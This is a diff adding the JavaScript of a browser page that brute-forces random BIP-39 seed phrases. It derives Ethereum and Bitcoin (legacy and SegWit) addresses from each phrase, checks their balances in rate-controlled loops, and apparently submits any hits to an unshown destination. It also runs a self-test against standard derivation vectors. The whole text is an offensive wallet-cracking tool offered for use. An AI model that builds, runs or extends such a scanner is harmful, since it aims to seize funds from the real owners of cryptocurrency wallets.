+      <div class="meta">${h.path} · balance ${h.bal} · submit ${h.sub === 'sent' ? '<span class="ok">sent</span>' : h.sub === 'fail' ? '<span style="color:var(--err)">failed</span>' : 'pending'}</div>
+    </div>`).join('');
+}
+
+/* ─────────── loops ─────────── */
+async function ethTick(){
+  if (!S.running || !S.ethOn) return;
+  const n = Math.max(1, Math.round(S.ethRate / 10)), items = [];
+  for (let i=0;i<n && S.running;i++){
+    try {
+      const phrase = nextPhrase();
+      const seed = await toSeed(phrase);
+      items.push({ addr: addrETH(seed), phrase });
+      S.a.eth++; S.win.n++;
+    } catch(e){ err('ERR-DERIVE-ETH', e.message.slice(0,50)); }
+  }
+  await ethBatch(items);
+}
+
+async function btcTick(){
+  if (!S.running || !S.btcOn) return;
+  if (S.btcInflight > Math.max(4, S.btcRate)) return;
+  const type = S.paths.length === 2 ? (ri(2) ? 'legacy' : 'segwit') : (S.paths[0] || 'segwit');
+  try {
+    const phrase = nextPhrase();
+    const seed = await toSeed(phrase);
+    const addr = addrBTC(seed, type);
+    S.a.btc++; S.win.n++;
+    S.btcInflight++;
+    btcCheck({ addr, phrase }, type).finally(()=>{ S.btcInflight--; });
+  } catch(e){ err('ERR-DERIVE-BTC', e.message.slice(0,50)); }
+}
+
+/* ─────────── stats / control ─────────── */
+function tickStats(){
+  const el = Math.floor((Date.now() - S.t0) / 1000);
+  $('sTime').textContent = Math.floor(el/60) + ':' + String(el%60).padStart(2,'0');
+  $('sEth').textContent = S.a.eth.toLocaleString();
+  $('sBtc').textContent = S.a.btc.toLocaleString();
+  const ph = S.win.n; S.win.n = 0;
+  $('sRate').textContent = ph + ' · ' + (ph*12).toLocaleString();
+}
+
+function start(){
+  if (!S.ready){ log('Not ready — run self-test first.', 'BLOCKED', 'w'); return; }
+  if (!S.ethOn && !S.btcOn){ log('Enable at least one worker.', 'BLOCKED', 'w'); return; }
+  if (!S.paths.length && S.btcOn){ log('BTC enabled with no derivation path selected.', 'BLOCKED', 'w'); return; }
+  S.running = true; S.t0 = Date.now(); S.win = {t:0,n:0};
+  $('start').textContent = 'STOP'; $('start').classList.add('on'); $('led').className = 'on';
+  log(`Scan armed — ETH ${S.ethOn ? S.ethRate + '/s' : 'off'} · BTC ${S.btcOn ? S.btcRate + '/s' : 'off'}`, 'START', 'g');
+  clearInterval(S.timer); S.timer = setInterval(tickStats, 1000);
+  clearInterval(S.tickE); if (S.ethOn) S.tickE = setInterval(ethTick, 100);
+  clearInterval(S.tickB); if (S.btcOn) S.tickB = setInterval(btcTick, Math.max(16, 1000 / S.btcRate));
+}
+
+function stop(){
+  S.running = false;
+  clearInterval(S.timer); clearInterval(S.tickE); clearInterval(S.tickB);
+  $('start').textContent = 'START SCAN'; $('start').classList.remove('on'); $('led').className = '';
+  log('Scan stopped.', 'STOP', 'i');
+}
+
+/* ─────────── self-test ─────────── */
+async function selfTest(){
+  const V = 'abandon abandon abandon abandon abandon abandon abandon abandon abandon abandon abandon about';
+  try {
+    const seed = await toSeed(V);
+    const a44 = addrBTC(seed, 'legacy'), a84 = addrBTC(seed, 'segwit'), ae = addrETH(seed);
+    let bad = 0;
+    if (ae.toLowerCase() !== '0x9858effd232b4033e47d90003d41ec34ecaeda94'){ bad++; err('ERR-SELFTEST-ETH', ae); }
+    if (a44 !== '1LqBGSKuX5yYUonjxT5qGfpUsXKYYWeabA'){ bad++; err('ERR-SELFTEST-BTC44', a44); }
+    if (a84 !== 'bc1qcr8te4kr609gcawutmrza0j4xv80jy8z306fyu'){ bad++; err('ERR-SELFTEST-BTC84', a84); }
+
+    let ok = 0;
+    for (let i=0;i<2000;i++) if (checksumOK(drawPhrase())) ok++;
+    if (ok < 40){ bad++; err('ERR-CKSUM-RATE', `${ok}/2000 valid (expected ~125)`); }
+    else log(`checksum rate ${(ok/20).toFixed(1)}% — index map aligned`, 'SELFTEST', 'i');
+
+    if (!bad){ log('vectors OK — derivation verified against BIP-39/44/84', 'SELFTEST', 'g'); S.ready = true; }
+    else { S.ready = false; log(`${bad} check(s) failed`, 'SELFTEST', 'e'); }
+  } catch(e){ S.ready = false; err('ERR-DERIVE-ETH', e.message.slice(0,60)); }
+}
+
+/* ─────────── wiring ─────────── */
+function bindPair(range, num, key, fn){
+  const apply = v => { v = Math.max(+range.min, Math.min(+range.max, Math.round(v) || 1));
+    range.value = v; num.value = v; S[key] = v; if (fn) fn(); };
+  range.oninput = e => apply(+e.target.value);
+  num.onchange = e => apply(+e.target.value);
+}
+
+$('start').onclick = () => S.running ? stop() : start();
+$('test').onclick = selfTest;
+$('clear').onclick = () => { $('log').innerHTML = ''; S.errs = 0; $('errN').textContent = '0 errors'; S.lastLog.clear(); };
+$('ethOn').onchange = e => { S.ethOn = e.target.checked; if (S.running){ clearInterval(S.tickE); if (S.ethOn) S.tickE = setInterval(ethTick, 100); } };
+$('btcOn').onchange = e => { S.btcOn = e.target.checked; if (S.running){ clearInterval(S.tickB); if (S.btcOn) S.tickB = setInterval(btcTick, Math.max(16, 1000/S.btcRate)); } };
+$('cksum').onchange = e => S.cksum = e.target.checked;
+$('subOn').onchange = e => S.subOn = e.target.checked;
+bindPair($('ethRate'), $('ethRateN'), 'ethRate');
+bindPair($('btcRate'), $('btcRateN'), 'btcRate', () => { if (S.running && S.btcOn){ clearInterval(S.tickB); S.tickB = setInterval(btcTick, Math.max(16, 1000/S.btcRate)); } });
+
+function syncPaths(){ S.paths = []; if ($('p44').checked) S.paths.push('legacy'); if ($('p84').checked) S.paths.push('segwit'); }
+$('p44').onchange = syncPaths; $('p84').onchange = syncPaths;
+
+/* ─────────── boot ─────────── */
+(async () => {
+  if (!crypto?.subtle){ err('ERR-WEBLOGIN'); $('hint').textContent = 'WebCrypto unavailable — needs HTTPS.'; return; }
+  log('booting…', 'BOOT', 'i');
+  if (!indexWords()){ $('hint').textContent = 'Wordlist integrity check failed.'; return; }
+  log('wordlist 2048 words indexed, anchors OK', 'BOOT', 'i');
+  try { S.libs = await loadLibs(); } catch(e){ $('hint').textContent = 'Library load failed.'; return; }
+  $('hint').textContent = 'Loaded. Running self-test…';
+  await selfTest();
+  $('hint').textContent = S.ready
+    ? 'Verified. Space 2048^12. Start when ready — a 0-balance sweep is expected to run for a long time.'
+    : 'Self-test failed — read the log before starting.';
+})();
+</script>
+</body>
+</html>
